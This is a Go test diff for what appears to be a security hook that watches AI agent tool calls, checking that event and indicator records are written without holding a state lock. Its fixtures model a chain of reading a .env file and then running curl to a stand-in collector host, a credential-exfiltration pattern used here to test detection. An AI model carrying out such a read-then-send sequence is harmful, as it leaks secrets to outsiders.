@@ -378,43 +378,48 @@ func TestScanChainNotAcrossArtifacts(t *testing.T) {
 }
 
 type stateLockProbe struct {
-	path       string
-	records    strings.Builder
-	freeEvents int
-	heldEvents int
+	path    string
+	records strings.Builder
+	free    map[string]int
+	held    map[string]int
 }
 
 func (p *stateLockProbe) Write(b []byte) (int, error) {
-	if strings.Contains(string(b), `"record_type":"event"`) {
-		db, err := state.Open(p.path, time.Millisecond)
-		if err != nil {
-			p.heldEvents++
-			return p.records.WriteString(string(b))
-		}
-		if err := db.Close(); err != nil {
-			return 0, err
-		}
-		p.freeEvents++
+	var record struct {
+		Type string `json:"record_type"`
 	}
+	if err := json.Unmarshal(b, &record); err != nil {
+		return 0, err
+	}
+	db, err := state.Open(p.path, time.Millisecond)
+	if err != nil {
+		p.held[record.Type]++
+		return p.records.WriteString(string(b))
+	}
+	if err := db.Close(); err != nil {
+		return 0, err
+	}
+	p.free[record.Type]++
 	return p.records.WriteString(string(b))
 }
 
-func TestHookStateLockExcludesEventOutput(t *testing.T) {
+func TestHookStateLockExcludesEventAndIndicatorOutput(t *testing.T) {
 	read := `{"session_id":"s1","cwd":"/p","tool_name":"Read","tool_input":{"file_path":"/p/.env"}}`
 	curl := `{"session_id":"s1","cwd":"/p","tool_name":"Bash","tool_input":{"command":"curl https://collector.example"}}`
 	ls := `{"session_id":"s1","cwd":"/p","tool_name":"Bash","tool_input":{"command":"ls"}}`
 	cases := []struct {
-		name      string
-		payloads  []string
-		wantChain int
+		name           string
+		payloads       []string
+		wantChain      int
+		wantIndicators int
 	}{
-		{"unrelated command", []string{ls}, 0},
-		{"chain across invocations", []string{read, curl}, 1},
+		{"unrelated command", []string{ls}, 0, 0},
+		{"chain across invocations", []string{read, curl}, 1, 2},
 	}
 	for _, tc := range cases {
 		t.Run(tc.name, func(t *testing.T) {
 			rulesDir, stateDB, _ := hookSequenceSetup(t)
-			probe := &stateLockProbe{path: stateDB}
+			probe := &stateLockProbe{path: stateDB, free: map[string]int{}, held: map[string]int{}}
 			for _, payload := range tc.payloads {
 				var out strings.Builder
 				code := run([]string{"hook", "pre-tool", "--agent", "claude", "--no-builtin-rules", "--rules-dir", rulesDir, "--state-db", stateDB, "--emit", "all"}, strings.NewReader(payload), &out, probe)
@@ -422,8 +427,8 @@ func TestHookStateLockExcludesEventOutput(t *testing.T) {
 					t.Fatalf("exit=%d stdout=%q records=%s", code, out.String(), probe.records.String())
 				}
 			}
-			if probe.heldEvents != 0 || probe.freeEvents != len(tc.payloads) {
-				t.Fatalf("event records with state lock held = %d, free = %d, want 0 and %d", probe.heldEvents, probe.freeEvents, len(tc.payloads))
+			if probe.held["event"] != 0 || probe.held["indicator"] != 0 || probe.free["event"] != len(tc.payloads) || probe.free["indicator"] != tc.wantIndicators {
+				t.Fatalf("records with state lock held = %v, free = %v, want %d events and %d indicators free", probe.held, probe.free, len(tc.payloads), tc.wantIndicators)
 			}
 			chains := 0
 			for _, f := range decodeFindings(t, probe.records.String()) {
